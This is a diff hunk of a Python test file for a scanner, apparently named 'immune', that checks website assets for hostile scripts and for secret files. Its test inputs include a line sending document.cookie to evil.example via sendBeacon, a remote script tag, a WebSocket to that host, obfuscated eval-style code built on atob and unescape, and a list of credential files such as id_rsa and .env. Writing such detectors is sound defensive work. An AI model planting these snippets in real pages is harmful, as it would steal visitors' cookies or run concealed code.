@@ -33,6 +33,9 @@ for bad in ('<script src="https://evil.example/x.js"></script>', "<script src='/
 assert immune.sense_scripts("assets/a.js", "fetch('https://aventi.app/x'); new URL(`https://${s}.goatcounter.com/count`)", R) == []
 assert immune.sense_scripts("assets/a.js", "navigator.sendBeacon('https://evil.example/c', document.cookie)", R)
 assert immune.sense_scripts("assets/a.js", "new WebSocket('wss://evil.example/s')", R)
+assert immune.sense_memory("assets/a.js", "const b = Uint8Array.from(atob(t), c => c.charCodeAt(0))", R) == [], "decoding data is not an infection"
+for bad in ("setTimeout(atob(x), 0)", "new Function(atob(x))()", "document.write(unescape(x))"):
+    assert immune.sense_memory("assets/a.js", bad, R), bad
 
 assert immune.sense_files(["index.html", "assets/site.js", ".env.example", "src/levels.json"], R) == []
 for bad in (".env", "a/.env.production", "deploy.pem", "data/requests.sqlite", "leads.csv", "backup.sql", "id_rsa", "keys/service-account-1.json", "providers.xlsx", ".npmrc"):
